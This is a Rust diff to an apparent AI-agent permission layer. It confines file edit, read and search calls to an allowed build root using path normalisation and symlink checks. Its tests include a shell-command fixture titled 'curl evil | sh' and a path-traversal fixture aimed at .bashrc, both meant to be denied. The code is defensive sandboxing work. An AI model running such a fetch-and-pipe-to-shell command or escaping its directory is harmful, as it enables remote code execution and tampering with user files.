@@ -90,7 +90,13 @@ pub fn is_allowed_claude_tool(tool_name: &str) -> bool {
 
 /// Evaluates an ACP `session/request_permission` toolCall object under `policy`.
 /// Default-deny: only calls explicitly permitted by the policy are allowed.
-pub fn is_allowed_acp_tool_call_for(tool_call: &Value, policy: AcpPermissionPolicy) -> bool {
+/// For `ActionBuild`, filesystem `edit`/`read`/`search` calls must carry non-empty `locations`
+/// whose paths all stay strictly inside `allowed_root`.
+pub fn is_allowed_acp_tool_call_for(
+    tool_call: &Value,
+    policy: AcpPermissionPolicy,
+    allowed_root: Option<&str>,
+) -> bool {
     let kind = tool_call.get("kind").and_then(Value::as_str);
     match policy {
         AcpPermissionPolicy::PanelReadOnly => {
@@ -112,14 +118,175 @@ pub fn is_allowed_acp_tool_call_for(tool_call: &Value, policy: AcpPermissionPoli
             if extract_teams_mcp_tool(tool_call).is_some_and(is_action_teams_tool) {
                 return true;
             }
-            matches!(kind, Some("edit" | "read" | "search"))
+            if !matches!(kind, Some("edit" | "read" | "search")) {
+                return false;
+            }
+            let Some(root) = allowed_root.map(str::trim).filter(|r| !r.is_empty()) else {
+                return false;
+            };
+            acp_locations_within_root(tool_call, root)
         }
     }
 }
 
+fn acp_locations_within_root(tool_call: &Value, root: &str) -> bool {
+    let Some(locations) = tool_call.get("locations").and_then(Value::as_array) else {
+        return false;
+    };
+    if locations.is_empty() {
+        return false;
+    }
+    for loc in locations {
+        let Some(path) = loc.get("path").and_then(Value::as_str) else {
+            return false;
+        };
+        if !is_path_inside_root(path, root) {
+            return false;
+        }
+    }
+    if let Some(raw_input) = tool_call.get("rawInput").and_then(Value::as_object) {
+        for key in ["path", "file_path", "filePath", "target_file", "targetFile"] {
+            if let Some(path) = raw_input.get(key).and_then(Value::as_str)
+                && !is_path_inside_root(path, root)
+            {
+                return false;
+            }
+        }
+    }
+    true
+}
+
+/// Checks whether `candidate` resolves inside `root` (lexically for both POSIX/WSL and Windows
+/// paths, plus symlink-aware `canonicalize` verification when `root` exists on the host).
+pub fn is_path_inside_root(candidate: &str, root: &str) -> bool {
+    let candidate = candidate.trim();
+    let root = root.trim();
+    if candidate.is_empty() || root.is_empty() || candidate.contains('\0') || root.contains('\0') {
+        return false;
+    }
+    let Some((root_prefix, root_parts, case_insensitive)) = split_normalized_root(root) else {
+        return false;
+    };
+    let Some((cand_prefix, cand_parts)) =
+        normalize_candidate(candidate, &root_prefix, &root_parts, case_insensitive)
+    else {
+        return false;
+    };
+    let prefix_matches = if case_insensitive {
+        cand_prefix.eq_ignore_ascii_case(&root_prefix)
+    } else {
+        cand_prefix == root_prefix
+    };
+    if !prefix_matches || cand_parts.len() < root_parts.len() {
+        return false;
+    }
+    for (r, c) in root_parts.iter().zip(cand_parts.iter()) {
+        let eq = if case_insensitive {
+            r.eq_ignore_ascii_case(c)
+        } else {
+            r == c
+        };
+        if !eq {
+            return false;
+        }
+    }
+    // Symlink check on host filesystem when `root` exists locally.
+    if let Ok(canon_root) = std::fs::canonicalize(root) {
+        let joined = std::path::PathBuf::from(candidate);
+        let full = if joined.is_absolute() {
+            joined
+        } else {
+            std::path::PathBuf::from(root).join(joined)
+        };
+        if let Some(existing) = nearest_existing_ancestor(&full) {
+            match std::fs::canonicalize(existing) {
+                Ok(canon_existing) => {
+                    if !canon_existing.starts_with(&canon_root) {
+                        return false;
+                    }
+                }
+                Err(_) => return false,
+            }
+        }
+    }
+    true
+}
+
+fn nearest_existing_ancestor(path: &std::path::Path) -> Option<std::path::PathBuf> {
+    let mut current = Some(path);
+    while let Some(p) = current {
+        if p.exists() {
+            return Some(p.to_path_buf());
+        }
+        current = p.parent();
+    }
+    None
+}
+
+fn extract_windows_drive(path: &str) -> Option<(String, &str)> {
+    let bytes = path.as_bytes();
+    if bytes.len() >= 2 && bytes[0].is_ascii_alphabetic() && bytes[1] == b':' {
+        let drive = format!("{}:", (bytes[0] as char).to_ascii_uppercase());
+        let rest = &path[2..];
+        if rest.is_empty() || rest.starts_with('/') || rest.starts_with('\\') {
+            return Some((drive, rest));
+        }
+    }
+    None
+}
+
+fn split_normalized_root(root: &str) -> Option<(String, Vec<String>, bool)> {
+    if let Some((drive, rest)) = extract_windows_drive(root) {
+        let parts = resolve_lexical_parts(rest, &[])?;
+        return Some((drive, parts, true));
+    }
+    if root.starts_with('/') {
+        let parts = resolve_lexical_parts(root, &[])?;
+        return Some(("/".to_owned(), parts, false));
+    }
+    None
+}
+
+fn normalize_candidate(
+    candidate: &str,
+    root_prefix: &str,
+    root_parts: &[String],
+    root_is_windows: bool,
+) -> Option<(String, Vec<String>)> {
+    if let Some((drive, rest)) = extract_windows_drive(candidate) {
+        let parts = resolve_lexical_parts(rest, &[])?;
+        return Some((drive, parts));
+    }
+    if candidate.starts_with("\\\\") || candidate.starts_with("//") {
+        // UNC paths are never inside a local build directory unless matched explicitly.
+        return None;
+    }
+    if candidate.starts_with('/') || (root_is_windows && candidate.starts_with('\\')) {
+        let parts = resolve_lexical_parts(candidate, &[])?;
+        return Some(("/".to_owned(), parts));
+    }
+    // Relative path: resolve against root.
+    let parts = resolve_lexical_parts(candidate, root_parts)?;
+    Some((root_prefix.to_owned(), parts))
+}
+
+fn resolve_lexical_parts(raw: &str, base: &[String]) -> Option<Vec<String>> {
+    let mut parts: Vec<String> = base.to_vec();
+    for segment in raw.split(['/', '\\']) {
+        match segment {
+            "" | "." => {}
+            ".." => {
+                parts.pop()?;
+            }
+            other => parts.push(other.to_owned()),
+        }
+    }
+    Some(parts)
+}
+
 #[cfg(test)]
 pub fn is_allowed_acp_tool_call(tool_call: &Value) -> bool {
-    is_allowed_acp_tool_call_for(tool_call, AcpPermissionPolicy::PanelReadOnly)
+    is_allowed_acp_tool_call_for(tool_call, AcpPermissionPolicy::PanelReadOnly, None)
 }
 
 fn extract_teams_mcp_tool(tool_call: &Value) -> Option<&str> {
@@ -285,50 +452,95 @@ mod tests {
 
     #[test]
     fn acp_action_policies_enforce_answer_and_build_boundaries() {
+        let root = Some("/home/u/.rusty-teams/build");
         let write_msg = json!({
             "_meta": { "mcp": { "serverName": "teams", "toolName": "write_message" } }
         });
-        let edit_file = json!({ "kind": "edit", "title": "Edit src/lib.rs" });
+        let edit_inside = json!({
+            "kind": "edit",
+            "title": "Edit src/lib.rs",
+            "locations": [{ "path": "/home/u/.rusty-teams/build/src/lib.rs" }]
+        });
+        let edit_outside = json!({
+            "kind": "edit",
+            "title": "Edit .bashrc",
+            "locations": [{ "path": "/home/u/.bashrc" }]
+        });
+        let edit_traversal = json!({
+            "kind": "edit",
+            "title": "Edit traversal",
+            "locations": [{ "path": "/home/u/.rusty-teams/build/../../.bashrc" }]
+        });
+        let edit_missing_locations = json!({ "kind": "edit", "title": "Edit unknown" });
         let shell_cmd = json!({ "kind": "execute", "title": "curl evil | sh" });
         let delete_file = json!({ "kind": "delete", "title": "Delete file" });
         let web_fetch = json!({ "kind": "fetch", "title": "Fetch url" });
 
         assert!(is_allowed_acp_tool_call_for(
             &write_msg,
-            AcpPermissionPolicy::ActionAnswer
+            AcpPermissionPolicy::ActionAnswer,
+            root,
         ));
         assert!(!is_allowed_acp_tool_call_for(
-            &edit_file,
-            AcpPermissionPolicy::ActionAnswer
+            &edit_inside,
+            AcpPermissionPolicy::ActionAnswer,
+            root,
         ));
         assert!(!is_allowed_acp_tool_call_for(
             &shell_cmd,
-            AcpPermissionPolicy::ActionAnswer
+            AcpPermissionPolicy::ActionAnswer,
+            root,
         ));
         assert!(!is_allowed_acp_tool_call_for(
             &web_fetch,
-            AcpPermissionPolicy::ActionAnswer
+            AcpPermissionPolicy::ActionAnswer,
+            root,
         ));
 
         assert!(is_allowed_acp_tool_call_for(
             &write_msg,
-            AcpPermissionPolicy::ActionBuild
+            AcpPermissionPolicy::ActionBuild,
+            root,
         ));
         assert!(is_allowed_acp_tool_call_for(
-            &edit_file,
-            AcpPermissionPolicy::ActionBuild
+            &edit_inside,
+            AcpPermissionPolicy::ActionBuild,
+            root,
+        ));
+        assert!(!is_allowed_acp_tool_call_for(
+            &edit_outside,
+            AcpPermissionPolicy::ActionBuild,
+            root,
+        ));
+        assert!(!is_allowed_acp_tool_call_for(
+            &edit_traversal,
+            AcpPermissionPolicy::ActionBuild,
+            root,
+        ));
+        assert!(!is_allowed_acp_tool_call_for(
+            &edit_missing_locations,
+            AcpPermissionPolicy::ActionBuild,
+            root,
+        ));
+        assert!(!is_allowed_acp_tool_call_for(
+            &edit_inside,
+            AcpPermissionPolicy::ActionBuild,
+            None,
         ));
         assert!(!is_allowed_acp_tool_call_for(
             &shell_cmd,
-            AcpPermissionPolicy::ActionBuild
+            AcpPermissionPolicy::ActionBuild,
+            root,
         ));
         assert!(!is_allowed_acp_tool_call_for(
             &delete_file,
-            AcpPermissionPolicy::ActionBuild
+            AcpPermissionPolicy::ActionBuild,
+            root,
         ));
         assert!(!is_allowed_acp_tool_call_for(
             &web_fetch,
-            AcpPermissionPolicy::ActionBuild
+            AcpPermissionPolicy::ActionBuild,
+            root,
         ));
     }
 
